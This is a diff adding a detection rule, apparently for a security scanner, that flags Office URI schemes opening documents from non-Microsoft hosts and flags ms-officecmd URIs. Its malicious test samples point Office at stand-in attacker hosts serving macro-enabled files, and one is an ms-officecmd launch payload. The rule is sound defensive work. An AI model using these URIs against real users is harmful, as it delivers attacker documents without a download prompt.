@@ -1,0 +1,21 @@
+name: medium-51-office-uri-remote
+severity: medium
+description: >
+  Detects Office URI schemes (ms-word, ms-excel and similar) that open a document from a non-Microsoft host, and ms-officecmd URIs.
+  Pasted into the Run dialog, these open attacker documents in Office without a browser download prompt.
+
+pattern: |
+  (?i)(\bms-(word|excel|powerpoint|visio|access|project|publisher|spd|infopath):(ofe|ofv|nft)\|u\|(?!https?://[\w.-]*\.(sharepoint|sharepoint-df|onedrive|live|office|office365)\.com/)(https?|file):|\bms-officecmd:)
+
+malicious:
+  - "ms-word:ofe|u|https://evil.example/invoice.docx"
+  - "ms-excel:ofv|u|http://203.0.113.8/sheet.xlsm"
+  - "ms-powerpoint:nft|u|https://evil.example/t.potm"
+  - 'ms-officecmd:{"id":3,"LocalProviders.LaunchOfficeAppForResult":{"details":{"appId":5,"name":"Teams"}}}'
+  - 'explorer "ms-word:ofe|u|file://203.0.113.9/share/doc.docm"'
+
+benign:
+  - "ms-word:ofe|u|https://contoso.sharepoint.com/sites/HR/Shared%20Documents/Policy.docx"
+  - "ms-excel:ofv|u|https://contoso-my.sharepoint.com/personal/a/Documents/Book.xlsx"
+  - "ms-settings:display"
+  - "ms-word:"
